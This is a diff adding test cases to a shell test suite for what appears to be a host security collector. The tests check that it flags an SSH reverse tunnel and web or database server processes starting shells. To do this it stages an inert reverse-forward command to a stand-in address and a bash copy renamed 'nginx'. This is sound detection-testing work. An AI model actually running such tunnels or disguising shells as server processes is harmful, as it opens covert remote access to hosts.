@@ -65,6 +65,26 @@ check "a tunnel tool dropped in /tmp is reported by name"         "$([ "$(count 
 for p in $PIDS; do kill -9 "$p" 2>/dev/null; done; PIDS=""
 rm -f "$W/chisel"
 
+# --- 1.23.0: a tunnel and a server process that starts a shell (any user) ---
+bash -c 'sleep 90; : ssh -fN -R 9000:localhost:22 bot@203.0.113.7' & PIDS="$PIDS $!"; disown
+cp "$(command -v bash)" "$W/nginx"
+"$W/nginx" -c 'sh -c "sleep 90; :"; :' & PIDS="$PIDS $!"; disown
+sleep 2
+run process l123
+check "an ssh reverse forward is reported as a tunnel"  "$([ "$(count 'Tunnel command line')" -ge 1 ] && echo 1 || echo 0)" "got $(count 'Tunnel command line')"
+check "a shell started by nginx is reported"            "$([ "$(count 'Server process started a shell')" -ge 1 ] && echo 1 || echo 0)" "got $(count 'Server process started a shell')"
+for p in $PIDS; do kill -9 "$p" 2>/dev/null; done; PIDS=""
+pkill -9 -f "$W/nginx" 2>/dev/null
+FN="$(awk '$0 ~ "^server_shell_label\\(\\) \\{" { grab = 1 } grab { print } grab && /^\}/ { exit }' "$COLLECTOR")"
+eval "$FN"
+ssl() { server_shell_label "$1" "$2" || echo none; }
+check "nginx -> id is High"                 "$(case "$(ssl nginx id)" in High*) echo 1 ;; *) echo 0 ;; esac)" "$(ssl nginx id)"
+check "php-fpm8.2 -> sh is Review"           "$(case "$(ssl php-fpm8.2 sh)" in Review*) echo 1 ;; *) echo 0 ;; esac)" "$(ssl php-fpm8.2 sh)"
+check "postgres -> bash is Review"           "$(case "$(ssl postgres bash)" in Review*) echo 1 ;; *) echo 0 ;; esac)"
+check "sshd -> bash is not a server shell"   "$([ "$(ssl sshd bash)" = none ] && echo 1 || echo 0)"
+check "node -> sh is not judged"             "$([ "$(ssl node sh)" = none ] && echo 1 || echo 0)"
+check "nginx -> nginx is not a shell"        "$([ "$(ssl nginx nginx)" = none ] && echo 1 || echo 0)"
+
 # --- finding ids are unique (any user) ---
 run process,network,indicators,sessions,users ids-any
 check "every finding id in a run is different" "$(python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8"))["findings"]; ids=[f["id"] for f in d]; print(1 if len(set(ids))==len(ids) else 0)' "$RUNJSON")"
